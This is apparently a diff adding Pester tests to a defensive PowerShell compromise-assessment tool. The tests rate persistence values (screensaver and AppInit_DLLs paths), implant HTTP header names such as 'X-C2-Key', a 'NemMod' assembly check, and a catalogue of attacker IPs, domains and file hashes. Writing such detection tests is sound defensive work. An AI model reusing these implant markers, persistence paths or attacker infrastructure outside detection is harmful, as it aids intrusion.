+            @{ Sid = 'S-1-5-21-1-2-3-512'; Name = 'Admins du domaine'; Hit = $true }   # a translated name
+            @{ Sid = 'S-1-5-21-1-2-3-519'; Name = ''; Hit = $true }
+            @{ Sid = 'S-1-5-21-1-2-3-518'; Name = ''; Hit = $true }
+            @{ Sid = ''; Name = 'Enterprise Admins'; Hit = $true }
+            @{ Sid = 'S-1-5-21-1-2-3-513'; Name = 'Domain Users'; Hit = $false }
+            @{ Sid = 'S-1-5-21-1-2-3-1512'; Name = 'Web Admins'; Hit = $false }
+            @{ Sid = 'S-1-5-32-544'; Name = 'Administrators'; Hit = $false }
+        ) {
+            Test-DomainAdminGroup $Sid $Name | Should -Be $Hit
+        }
+        It 'rates the DSHBackdoor start-up value <Value> as <Sev> (Threatray)' -ForEach @(
+            @{ Value = 'C:\Users\a\AppData\Roaming\PhotoFrame.scr'; Sev = 'Medium' }
+            @{ Value = 'wscript-host.cmd'; Sev = 'Medium' }
+            @{ Value = '"C:\x\wscript-host.cmd"'; Sev = 'Medium' }
+            @{ Value = 'C:\Windows\system32\scrnsave.scr'; Sev = 'Info' }
+            @{ Value = 'C:\x\myPhotoFrame.scr'; Sev = 'Info' }
+            @{ Value = ''; Sev = $null }
+        ) {
+            Get-DshValueRating $Value | Should -Be $Sev
+        }
+        It 'rates the AppInit_DLLs value <Value> as <Sev> (Lupovis)' -ForEach @(
+            @{ Value = 'C:\Windows\Temp\SvcTelemetry.dll'; Sev = 'Medium' }
+            @{ Value = 'C:\ProgramData\x\a.dll'; Sev = 'Medium' }
+            @{ Value = 'C:\Users\Public\a.dll'; Sev = 'Medium' }
+            @{ Value = 'C:\Users\svc\AppData\Local\Temp\a.dll'; Sev = 'Medium' }
+            @{ Value = 'C:\PROGRA~1\Vendor\hook.dll'; Sev = 'Info' }
+            @{ Value = ''; Sev = $null }
+            @{ Value = ' '; Sev = $null }
+        ) {
+            Get-AppInitRating $Value | Should -Be $Sev
+        }
+        It 'reads the NemMod assembly name (Arctic Wolf)' {
+            $p = Join-Path $TestDrive 'ns2.dll'
+            Copy-Item -LiteralPath ([psobject].Assembly.Location) -Destination $p
+            Test-NemModAssembly $p | Should -BeFalse
+            $saved = $script:NemModAssemblyName
+            try {
+                $script:NemModAssemblyName = 'System.Management.Automation'
+                Test-NemModAssembly $p | Should -BeTrue
+            } finally { $script:NemModAssemblyName = $saved }
+            $script:NemModAssemblyName | Should -Be 'NemMod'
+            $t = Join-Path $TestDrive 'plain.dll'; Set-Content -LiteralPath $t -Value 'not an assembly'
+            Test-NemModAssembly $t | Should -BeFalse
+        }
+        It 'treats the logged header <Name> as <Side>' -ForEach @(
+            @{ Name = 'cs(X-Nem)'; Side = 'Request' }, @{ Name = 'cs(X-Q)'; Side = 'Request' }, @{ Name = 'cs(X-C2-Key)'; Side = 'Request' }
+            @{ Name = 'sc(X-Nms-O7)'; Side = 'Response' }, @{ Name = 'sc(X-Nms-O11)'; Side = 'Response' }, @{ Name = 'sc(X-Nms-F1)'; Side = 'Response' }
+            @{ Name = 'sc(X-Nonce)'; Side = $null }, @{ Name = 'cs(X-Tok)'; Side = $null }
+        ) {
+            Get-ImplantFieldSide $Name | Should -Be $Side
+        }
+        It 'rates a match of the genuine Zoom file by its folder: <Path> is <Sev> (N-able)' -ForEach @(
+            @{ Path = 'C:\Windows\Temp\W123\zoom.exe'; Sev = 'High' }
+            @{ Path = 'C:\Users\web\AppData\Local\Temp\W9\zoom.exe'; Sev = 'High' }
+            @{ Path = 'C:\Windows\SystemTemp\W9\zoom.exe'; Sev = 'High' }
+            @{ Path = 'C:\Program Files\Zoom\bin\zoom.exe'; Sev = 'Medium' }
+            @{ Path = 'C:\ProgramData\zoom.exe'; Sev = 'Medium' }
+        ) {
+            Get-HashMatchSeverity '9783cdd475c54ec21a035b5035c80329fa14be830c71c7c133de06ed98ad86d8' $Path | Should -Be $Sev
+        }
+        It 'keeps every other hash match High wherever it is' {
+            Get-HashMatchSeverity '187589387605f7975f2c7bd087e9af4d9599c9e8071cb121c2070b17aa9bd753' 'C:\inetpub\wwwroot\bin\ns2.dll' | Should -Be 'High'
+        }
+    }
+
+    Context 'catalogue' {
+        It 'lists the first-hand indicators of the sixteenth pass' {
+            foreach ($ip in '89.117.1.18', '2.56.122.244', '172.86.118.64', '91.213.189.7', '132.243.219.70', '104.245.174.100', '223.165.4.130') { $IocIPs | Should -Contain $ip; $SharedInfraIPs | Should -Not -Contain $ip }
+            foreach ($ip in '82.223.0.171', '101.43.48.195', '188.166.101.170', '142.93.230.41', '106.36.197.238', '159.122.90.5', '176.123.6.128') { $IocIPs | Should -Contain $ip; $SharedInfraIPs | Should -Contain $ip }
+            foreach ($d in 'yk.bjgdgn.com', 'cloudharborr.com', 'pub-9f713b44098e49fc88246a955a24dd58.r2.dev', 'ftalr-45-83-220-211.free.pinggy.net') { $IocDomains | Should -Contain $d }
+            foreach ($h in '187589387605f7975f2c7bd087e9af4d9599c9e8071cb121c2070b17aa9bd753', '671d8c70f9ecdc6f87dd80a526bff7cc7a0d17ed31f164cf5fe4c52764c1d371',
+                '6324a862350dda09217a62f19f42fdbcd727d7638c2ddaab42d35b79c74a2be5', '02e9e5b9a2a42de6e187bb0729368d0fd11682ca4e56be661137acbc9d7f2fe7') { $IocHashes.ContainsKey($h) | Should -BeTrue -Because $h }
+        }
+        It 'leaves out a vendor driver, victims used as scanners and a lower-confidence server' {
+            $IocHashes.ContainsKey('5ab36c116767eaae53a466fbc2dae7cfd608ed77721f65e83312037fbd57c946') | Should -BeFalse
+            foreach ($ip in '88.205.25.50', '51.83.223.106', '192.99.10.105', '51.75.134.203', '85.155.15.3') { $IocIPs | Should -Not -Contain $ip }
+            foreach ($d in 'r2.dev', 'pinggy.net', 'free.pinggy.net') { $IocDomains | Should -Not -Contain $d }
+        }
     }
 }
